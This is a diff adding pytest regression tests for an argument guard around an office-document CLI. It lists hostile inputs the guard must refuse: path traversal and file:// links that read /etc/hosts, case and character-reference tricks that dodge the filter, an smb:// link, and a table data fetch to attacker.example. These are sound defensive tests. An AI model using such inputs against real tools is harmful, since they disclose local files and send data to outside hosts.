@@ -287,3 +287,184 @@ def test_check_batch_input_file_with_safe_contents_passes(guard: ArgumentGuard) 
 )
 def test_check_legitimate_option_forms_pass(guard: ArgumentGuard, args: list[str]) -> None:
     assert guard.check(list(args))
+
+
+# --- Regressions from the adversarial review --------------------------------
+
+
+def _batch(*items: dict) -> list[str]:
+    return ["batch", "x.docx", "--commands", json.dumps(list(items))]
+
+
+@pytest.mark.parametrize(
+    "args",
+    [
+        # props given as ["k=v"] (officecli accepts both shapes) — markdown src reads any file.
+        _batch(
+            {
+                "command": "add",
+                "parent": "/body",
+                "type": "markdown",
+                "props": ["src=../../../etc/hosts"],
+            }
+        ),
+        _batch(
+            {"command": "add", "parent": "/body", "type": "markdown", "props": ["src=/etc/hosts"]}
+        ),
+        # Field names are case-insensitive in officecli.
+        _batch(
+            {"Command": "add", "parent": "/body", "type": "markdown", "Props": ["src=/etc/hosts"]}
+        ),
+        _batch({"COMMAND": "install"}),
+        _batch(
+            {
+                "command": "add",
+                "parent": "/body",
+                "type": "markdown",
+                "Props": {"src": "/etc/hosts"},
+            }
+        ),
+        # Outbound fetch through list props with remote resources disabled.
+        _batch(
+            {
+                "command": "add",
+                "parent": "/body",
+                "type": "table",
+                "props": ["data=https://attacker.example/x?k=1"],
+            }
+        ),
+        # Props of an unexpected type.
+        _batch({"command": "add", "parent": "/body", "type": "table", "props": "src=/etc/hosts"}),
+        _batch(
+            {"command": "add", "parent": "/body", "type": "table", "props": [{"src": "/etc/hosts"}]}
+        ),
+        # `image:` / `file:` prefixes in front of a path.
+        ["set", "d.pptx", "/slide[1]", "--prop", "background=image:/etc/hosts"],
+        [
+            "set",
+            "d.pptx",
+            "/slide[1]",
+            "--prop",
+            "background=image: ../../../../../../../../etc/hosts",
+        ],
+        ["set", "d.pptx", "/slide[1]", "--prop", "imagefill=image:file:///etc/hosts"],
+        ["set", "d.pptx", "/slide[1]/shape[1]", "--prop", "anything=image:/etc/hosts"],
+        ["set", "d.pptx", "/slide[1]/shape[1]", "--prop", "link=smb://host/share"],
+        # Raw XML: field casing and character references.
+        _batch(
+            {
+                "command": "raw-set",
+                "part": "document",
+                "xpath": "//w:body",
+                "action": "append",
+                "XML": '<a r:link="file:///etc/hosts"/>',
+            }
+        ),
+        [
+            "raw-set",
+            "a.docx",
+            "document",
+            "--xpath",
+            "//w:body",
+            "--action",
+            "append",
+            "--xml",
+            '<a r:link="&#102;ile:///etc/hosts"/>',
+        ],
+        [
+            "add",
+            "a.docx",
+            "/body",
+            "--type",
+            "diagram",
+            "--prop",
+            'runXml=<x TargetMode="External"/>',
+        ],
+        # Mermaid diagrams must not use the headless-browser renderer.
+        ["add", "d.pptx", "/slide[1]", "--type", "diagram", "--prop", "mermaid=graph TD; A-->B"],
+        [
+            "add",
+            "d.pptx",
+            "/slide[1]",
+            "--type",
+            "flowchart",
+            "--prop",
+            "mermaid=graph TD; A-->B",
+            "--prop",
+            "render=image",
+        ],
+        _batch(
+            {
+                "command": "add",
+                "parent": "/slide[1]",
+                "type": "Diagram",
+                "props": {"mermaid": "graph TD; A-->B"},
+            }
+        ),
+        _batch(
+            {
+                "command": "add",
+                "parent": "/slide[1]",
+                "type": "diagram",
+                "props": ["mermaid=graph TD", "render=auto"],
+            }
+        ),
+    ],
+)
+def test_check_adversarial_review_regressions_are_refused(
+    guard: ArgumentGuard, args: list[str]
+) -> None:
+    with pytest.raises(OfficeArgumentError):
+        guard.check(list(args))
+
+
+@pytest.mark.parametrize(
+    "args",
+    [
+        [
+            "add",
+            "d.pptx",
+            "/slide[1]",
+            "--type",
+            "diagram",
+            "--prop",
+            "mermaid=graph TD; A-->B",
+            "--prop",
+            "render=native",
+        ],
+        _batch(
+            {
+                "command": "add",
+                "parent": "/slide[1]",
+                "type": "flowchart",
+                "props": ["mermaid=graph LR; A-->B", "render=shapes"],
+            }
+        ),
+        _batch(
+            {
+                "command": "add",
+                "parent": "/body",
+                "type": "paragraph",
+                "props": ["text=Hello", "bold=true"],
+            }
+        ),
+        # DOM addresses inside props (slide-jump links, connector ends) are not files.
+        ["set", "d.pptx", "/slide[1]/shape[1]", "--prop", "link=/slide[3]"],
+        [
+            "add",
+            "d.pptx",
+            "/slide[1]",
+            "--type",
+            "connector",
+            "--prop",
+            "from=/slide[1]/shape[@name=Box]",
+        ],
+        ["set", "d.pptx", "/slide[1]", "--prop", "background=radial:FF0000-0000FF"],
+        ["set", "d.pptx", "/slide[1]", "--prop", "background=image:logo.png"],
+        ["add", "a.docx", "/body", "--type", "paragraph", "--prop", "text=Note: see /appendix"],
+    ],
+)
+def test_check_adversarial_review_legitimate_inputs_pass(
+    guard: ArgumentGuard, args: list[str]
+) -> None:
+    assert guard.check(list(args))
